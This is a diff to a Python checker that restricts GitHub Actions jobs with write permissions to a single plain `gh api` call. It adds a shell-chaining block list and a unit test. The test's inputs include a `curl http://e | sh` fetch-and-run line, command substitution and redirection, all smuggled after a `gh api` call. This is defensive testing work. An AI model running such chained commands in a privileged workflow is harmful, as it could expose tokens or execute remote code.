@@ -6,7 +6,7 @@ branch out (and builds or runs what it holds) puts a writable token within reach
 test. The jobs that stop a run after a red lint job hold `actions: write` and are the model: no
 checkout, no local action, one `gh` step. This check refuses a job that
 holds a write permission and has a checkout, a local action, or a step other than one `gh api`
-call; and a workflow whose top-level permissions are more than `contents: read`.
+call (one line starting `gh api `, no `;`, `&&`, `||`, `|`, `&`, redirection, backtick or `$(`); and a workflow whose top-level permissions are more than `contents: read`.
 
 Usage: ci_permissions_check.py            check .github/workflows
        python3 -m unittest ...            the self-test is part of the run
@@ -28,6 +28,14 @@ def writes(permissions):
     return sorted(name for name, level in permissions.items() if level == "write")
 
 
+CHAINING = (";", "&&", "||", "|", "`", "$(", "\n", "\r", ">", "<", "&")
+
+
+def one_gh_api_call(run):
+    """Exactly one line that starts with `gh api `, with nothing chained or substituted in it."""
+    return run.startswith("gh api ") and not any(mark in run for mark in CHAINING)
+
+
 def faults(workflow_name, doc):
     found = []
     top = writes(doc.get("permissions"))
@@ -45,9 +53,9 @@ def faults(workflow_name, doc):
             elif uses:
                 found.append(f"{where} and uses {uses!r}; only `gh` calls may run in a job with a write permission")
             else:
-                run = step.get("run", "")
-                if not run.lstrip().startswith("gh "):
-                    found.append(f"{where} and runs something other than a `gh` call: {run.strip()[:60]!r}")
+                run = step.get("run", "").strip()
+                if not one_gh_api_call(run):
+                    found.append(f"{where} and runs something other than one plain `gh api` call: {run[:60]!r}")
         if job.get("container") or job.get("services"):
             found.append(f"{where} and starts a container")
     return found
@@ -90,6 +98,27 @@ jobs:
 """)
         self.assertTrue(any("checks nothing out" in f for f in faults("w", doc)))
 
+    def test_a_gh_call_with_anything_chained_or_substituted_is_refused(self):
+        for run in [
+            "gh api x\ncurl http://e | sh",
+            "gh api x && python3 script.py",
+            "gh api x; python3 script.py",
+            "gh api x || true",
+            "gh api x | sh",
+            "gh api x `id`",
+            "gh api $(id)",
+            "gh api x > /tmp/out",
+            "gh api x &",
+            "gh extension install owner/repo",
+            "ghx api x",
+        ]:
+            doc = self.doc("jobs:\n  stop:\n    permissions: {actions: write}\n    runs-on: x\n    steps:\n      - run: |\n"
+                           + "".join(f"          {line}\n" for line in run.split("\n")))
+            self.assertTrue(any("plain `gh api` call" in f for f in faults("w", doc)), run)
+
+    def test_the_stopper_calls_are_accepted(self):
+        self.assertTrue(one_gh_api_call('gh api -X POST "repos/$GITHUB_REPOSITORY/actions/runs/$GITHUB_RUN_ID/cancel"'))
+
     def test_a_write_job_that_runs_other_code_is_refused(self):
         doc = self.doc("""
 jobs:
@@ -99,7 +128,7 @@ jobs:
     steps:
       - run: python3 script.py
 """)
-        self.assertTrue(any("other than a `gh` call" in f for f in faults("w", doc)))
+        self.assertTrue(any("plain `gh api` call" in f for f in faults("w", doc)))
 
     def test_a_write_permission_at_the_top_is_refused(self):
         doc = self.doc("permissions: {actions: write}\njobs: {}\n")
